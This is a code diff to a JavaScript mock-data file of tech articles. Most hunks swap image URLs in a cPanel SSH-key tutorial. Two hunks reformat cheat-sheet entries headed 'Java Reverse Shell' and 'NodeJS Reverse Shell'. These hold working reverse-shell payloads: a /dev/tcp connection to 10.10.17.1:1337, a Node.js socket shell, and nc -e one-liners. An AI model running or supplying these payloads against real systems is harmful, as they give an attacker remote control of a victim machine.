@@ -174,7 +174,11 @@ export const mockArticleDetails = [
     "type": 3,
     "asc_index": 7,
     "title": "Java Reverse Shell",
-    "value": "r = Runtime.getRuntime()<br/>\r\n\r\np = r.exec([\"/bin/bash\",\"-c\",\"exec 5<>/dev/tcp/10.10.17.1/1337;cat <&5 | while read line; do \\$line 2>&5 >&5; done\"] as String[]) <br/>\r\n\r\np.waitFor()\r\n",
+    "value": `r = Runtime.getRuntime()
+
+p = r.exec(["/bin/bash","-c","exec 5<>/dev/tcp/10.10.17.1/1337;cat <&5 | while read line; do \$line 2>&5 >&5; done"] as String[]) 
+
+p.waitFor()`,
     "before_description": "",
     "after_description": "",
     "created_at": "2022-02-07 00:26:29",
@@ -187,7 +191,27 @@ export const mockArticleDetails = [
     "type": 3,
     "asc_index": 8,
     "title": "NodeJS Reverse Shell",
-    "value": "(function(){<br/>\r\n    var net = require(\"net\"),<br/>\r\n        cp = require(\"child_process\"),<br/>\r\n        sh = cp.spawn(\"/bin/sh\", []);<br/>\r\n    var client = new net.Socket();<br/>\r\n    client.connect(80, \"xxx.xxx.xxx.xxx\", function(){<br/>\r\n        client.pipe(sh.stdin);<br/>\r\n        sh.stdout.pipe(client);<br/>\r\n        sh.stderr.pipe(client);<br/>\r\n    });<br/>\r\n    return /a/; // Prevents the Node.js application form crashing<br/>\r\n})();<br/>\r\n<br/>\r\nor<br/>\r\n<br/>\r\nrequire('child_process').exec('nc -e /bin/sh xxx.xxx.xxx.xxx 80')\r\n<br/>\r\nor<br/>\r\n<br/>\r\n-var x = global.process.mainModule.require<br/>\r\n-x('child_process').exec('nc xxx.xxx.xxx.xxx 80 -e /bin/bash')<br/>",
+    "value": `(function(){
+  const net = require("net"),
+      cp = require("child_process"),
+      sh = cp.spawn("/bin/sh", []);
+  const client = new net.Socket();
+  client.connect(80, "xxx.xxx.xxx.xxx", function(){
+      client.pipe(sh.stdin);
+      sh.stdout.pipe(client);
+      sh.stderr.pipe(client);
+  });
+  return /a/; // Prevents the Node.js application form crashing
+})();
+
+or
+
+require('child_process').exec('nc -e /bin/sh xxx.xxx.xxx.xxx 80')
+
+or
+
+-var x = global.process.mainModule.require
+-x('child_process').exec('nc xxx.xxx.xxx.xxx 80 -e /bin/bash')`,
     "before_description": "",
     "after_description": "",
     "created_at": "2022-02-07 00:26:29",
@@ -1374,7 +1398,7 @@ Ok`,
     "type": 1,
     "asc_index": 2,
     "title": "Generate ssh on terminal",
-    "value": "https://d2y7r2fmr1u4v.cloudfront.net/article/how-to-enable-ssh-in-cpanel/4.png",
+    "value": "media/articles/how-to-enable-ssh-in-cpanel/generate-ssh-key-command-line.png",
     "before_description": "Open your terminal and generate ssh key with this command \"ssh-keygen -t rsa -C youremail@demo.com\"",
     "after_description": "you will get 2 files ( private and public key ). we have to import these keys to our cpanel. let's go to cpanel.",
     "created_at": "2022-02-27 11:10:29",
@@ -1387,7 +1411,7 @@ Ok`,
     "type": 1,
     "asc_index": 3,
     "title": "Manage ssh access in cPanel",
-    "value": "https://d2y7r2fmr1u4v.cloudfront.net/article/how-to-enable-ssh-in-cpanel/1.png",
+    "value": "media/articles/how-to-enable-ssh-in-cpanel/ssh-access-cpanel.png",
     "before_description": "Login to your cpanel and search \"SSH Acces\". please refer this screen shoot.",
     "after_description": "",
     "created_at": "2022-02-27 11:10:29",
@@ -1400,7 +1424,7 @@ Ok`,
     "type": 1,
     "asc_index": 4,
     "title": "",
-    "value": "https://d2y7r2fmr1u4v.cloudfront.net/article/how-to-enable-ssh-in-cpanel/2.png",
+    "value": "media/articles/how-to-enable-ssh-in-cpanel/manage-ssh-keys-cpanel.png",
     "before_description": "Click on Manage SSH Keys",
     "after_description": "",
     "created_at": "2022-02-27 11:10:29",
@@ -1413,7 +1437,7 @@ Ok`,
     "type": 1,
     "asc_index": 5,
     "title": "",
-    "value": "https://d2y7r2fmr1u4v.cloudfront.net/article/how-to-enable-ssh-in-cpanel/3.png",
+    "value": "media/articles/how-to-enable-ssh-in-cpanel/import-ssh-key-cpanel.png",
     "before_description": "Click Import Key",
     "after_description": "",
     "created_at": "2022-02-27 11:10:29",
@@ -1426,7 +1450,7 @@ Ok`,
     "type": 1,
     "asc_index": 6,
     "title": "",
-    "value": "https://d2y7r2fmr1u4v.cloudfront.net/article/how-to-enable-ssh-in-cpanel/5.png",
+    "value": "media/articles/import-ssh-private-public-key-to-cpanel.png",
     "before_description": "import your private key and public key as the following screen shoot.",
     "after_description": "",
     "created_at": "2022-02-27 11:10:29",
@@ -1439,7 +1463,7 @@ Ok`,
     "type": 1,
     "asc_index": 7,
     "title": "",
-    "value": "https://d2y7r2fmr1u4v.cloudfront.net/article/how-to-enable-ssh-in-cpanel/6.png",
+    "value": "media/articles/how-to-enable-ssh-in-cpanel/check-import-ssh-key-cpanel.png",
     "before_description": "our key will be added as the following screen shoot.",
     "after_description": "but our key can not be used until we authorize it.",
     "created_at": "2022-02-27 11:10:29",
@@ -1452,7 +1476,7 @@ Ok`,
     "type": 1,
     "asc_index": 8,
     "title": "",
-    "value": "https://d2y7r2fmr1u4v.cloudfront.net/article/how-to-enable-ssh-in-cpanel/7.png",
+    "value": "media/articles/how-to-enable-ssh-in-cpanel/authorize-ssh-key-cpanel.png",
     "before_description": "let's authorize our key.",
     "after_description": "After we authorize our key, we can start make login through ssh connection.",
     "created_at": "2022-02-27 11:10:29",
